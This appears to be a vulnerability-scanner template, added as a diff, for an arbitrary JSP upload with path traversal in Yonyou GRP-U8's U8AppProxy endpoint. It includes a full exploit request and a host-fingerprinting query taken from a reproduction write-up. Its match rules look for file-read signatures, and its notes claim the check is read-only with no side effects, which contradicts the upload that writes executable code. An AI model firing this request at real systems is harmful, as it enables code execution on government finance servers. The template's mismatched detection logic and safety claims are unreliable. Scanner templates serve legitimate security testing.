@@ -1,0 +1,97 @@
+Id:
+VulnIde: 'vuln-Tss-0394-2'
+Name: '用友GRP-U8-任意文件上传-U8AppProxy'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/U8AppProxy?gnid=myinfo&id=saveheader&zydm=../../hello_U8'
+    Headers: |-
+      Cookie: JSESSIONID=635F2271089E7A7E66F3F84824553DEE
+      Content-Type: multipart/form-data; boundary=59229605f98b8cf290a7b8908b34616b
+    PostData: |-
+      --59229605f98b8cf290a7b8908b34616b
+      Content-Disposition: form-data; name="file"; filename="1.jsp"
+      Content-Type: image/png
+      <%out.println(111*111);new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+      --59229605f98b8cf290a7b8908b34616b--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】免责声明
+
+  此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！
+
+  0x01 产品简介
+
+  用友GRP-U8 行政事业内控管理软件是用友公司专注于国家电子政务事业，基于云计算技术所推出的新一代产品，是我国行政事业财务领域最专业的政府财务管理软件。
+
+
+
+
+
+  0x02 漏洞概述
+
+  用友GRP-U8 行政事业内控管理系统某接口存在一个任意文件上传漏洞，该漏洞使得攻击者可以在受影响的系统上上传恶意文件，潜在风险包括远程执行恶意代码、访问敏感数据，以及其他危险操作。攻击者可以通过上传恶意文件来滥用系统，可能导致灾难性后果。
+
+  0x03 网络测绘
+
+
+  body="GRP-U8" || body="R9iPortal"
+
+  0x04 漏洞复现
+
+
+
+
+
+
+  POST /U8AppProxy?gnid=myinfo&id=saveheader&zydm=../../hello_U8 HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  DNT: 1
+  Connection: close
+  Cookie: JSESSIONID=635F2271089E7A7E66F3F84824553DEE
+  Upgrade-Insecure-Requests: 1
+  If-Modified-Since: Mon, 01 Feb 2016 08:01:00 GMT
+  If-None-Match: W/"5732-1454313660000"
+  Content-Type: multipart/form-data; boundary=59229605f98b8cf290a7b8908b34616b
+  Accept-Encoding: gzip
+  Content-Length: 194
+
+  --59229605f98b8cf290a7b8908b34616b
+  Content-Disposition: form-data; name="file"; filename="1.jsp"
+  Content-Type: image/png
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-5914）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
